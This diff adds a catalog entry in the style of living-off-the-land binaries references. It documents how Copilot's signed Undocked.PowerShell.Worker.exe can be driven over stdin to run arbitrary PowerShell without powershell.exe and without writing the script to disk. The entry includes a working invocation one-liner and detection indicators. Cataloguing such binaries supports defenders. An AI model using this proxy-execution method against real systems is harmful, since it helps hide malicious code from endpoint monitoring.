@@ -1,0 +1,28 @@
+---
+Name: Undocked.PowerShell.Worker.exe
+Description: PowerShell execution host that ships with the Microsoft Copilot app, in its `undocked_copilot` folder. It is not part of Windows - it arrives with the Copilot app from the Microsoft Store, and was tested on app build 160.0.4443.21 with binary version 160.0.23.0. It embeds the full PowerShell SDK 7.6.6 and executes script text received over stdin as length-prefixed JSON frames, returning the output over stdout. Execution happens inside the signed process itself - no powershell.exe and no pwsh.exe is started, and the script text never reaches disk.
+Author: Noam Pomerantz
+Created: 2026-12-17
+Commands:
+  - Command: |-
+      $w="C:\Program Files (x86)\Microsoft\Copilot\Application\undocked_copilot\Undocked.PowerShell.Worker.exe"; $j='{"type":"invoke","invocationId":"11111111-1111-1111-1111-111111111111","script":"whoami","boundedResultsEnabled":false}'; $i=New-Object Diagnostics.ProcessStartInfo -Property @{FileName=$w;Arguments='-?';WorkingDirectory=(Split-Path $w);RedirectStandardInput=$true;RedirectStandardOutput=$true;UseShellExecute=$false;CreateNoWindow=$true}; $p=[Diagnostics.Process]::Start($i); $b=[Text.Encoding]::UTF8.GetBytes($j); $l=[BitConverter]::GetBytes([uint32]$b.Length); [Array]::Reverse($l); $p.StandardInput.BaseStream.Write($l,0,4); $p.StandardInput.BaseStream.Write($b,0,$b.Length); $p.StandardInput.BaseStream.Flush(); Start-Sleep 5; $p.Kill(); $p.StandardOutput.ReadToEnd()
+    Description: Executes the PowerShell in the "script" field inside the signed binary and returns its output. A frame is a 4-byte big-endian length followed by UTF-8 JSON, and "type" must be the first property of the object. The binary also requires at least one command line argument, any argument, and must run with its own folder as the working directory - both are set in the command above. The script is a JSON string value, so backslashes and quotes inside it must be JSON escaped, or forward slashes can be used in paths. Verified - the binary answers `{"type":"ready","protocolVersion":6}`, then `{"type":"accepted"...}`, then `{"type":"completed"..."result":{"exitCode":0,"output":"..."}}` carrying the script output; a script that wrote a file created it, and the process name read from inside the script itself came back as Undocked.PowerShell.Worker, so the code ran in the signed process and not in a child.
+    Usecase: Execute arbitrary PowerShell through a Microsoft signed binary, outside System32, without starting powershell.exe or pwsh.exe and without writing the script to disk.
+    Category: Execute
+    Privileges: User
+    MitreID: T1059.001
+    OperatingSystem: Windows 10, Windows 11
+    Tags:
+      - Execute: PowerShell
+Full_Path:
+  - Path: C:\Program Files (x86)\Microsoft\Copilot\Application\undocked_copilot\Undocked.PowerShell.Worker.exe
+Detection:
+  - IOC: Undocked.PowerShell.Worker.exe whose parent process is not copilotapp.exe or copilotapphost.exe
+  - IOC: Undocked.PowerShell.Worker.exe with a child process other than conhost.exe, for example cmd.exe
+  - IOC: Undocked.PowerShell.Worker.exe started with a redirected stdin or stdout handle
+  - IOC: Undocked.PowerShell.Worker.exe running while no Copilot app process is present
+Resources:
+  - Link: https://learn.microsoft.com/en-us/powershell/scripting/developer/hosting/writing-a-windows-powershell-host-application
+Acknowledgement:
+  - Person: Noam Pomerantz
+    Handle: '@pumi96'
